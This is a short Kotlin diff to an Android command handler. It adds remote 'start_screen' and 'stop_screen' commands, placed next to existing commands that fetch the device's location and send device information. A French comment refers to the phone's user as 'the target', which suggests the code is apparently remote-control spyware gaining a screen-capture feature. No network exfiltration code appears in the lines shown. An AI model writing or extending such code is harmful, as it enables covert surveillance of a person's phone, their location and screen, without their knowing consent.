@@ -35,6 +35,18 @@ class CommandHandler(private val context: Context) {
             // ── Position ──
             "get_location" -> LocationManager(context).getCurrentLocation()
 
+            // ── Capture d'écran ──
+            "start_screen" -> {
+                // Demande la permission MediaProjection à la cible
+                ScreenPermissionActivity.requestPermission(context) { resultCode, data ->
+                    ScreenCaptureManager(context).start(resultCode, data)
+                }
+            }
+            "stop_screen" -> {
+                // Arrêt de la capture (géré par le singleton si besoin)
+                Log.d(TAG, "Arrêt capture d'écran demandé")
+            }
+
             // ── Infos appareil ──
             "get_info" -> sendDeviceInfo()
 
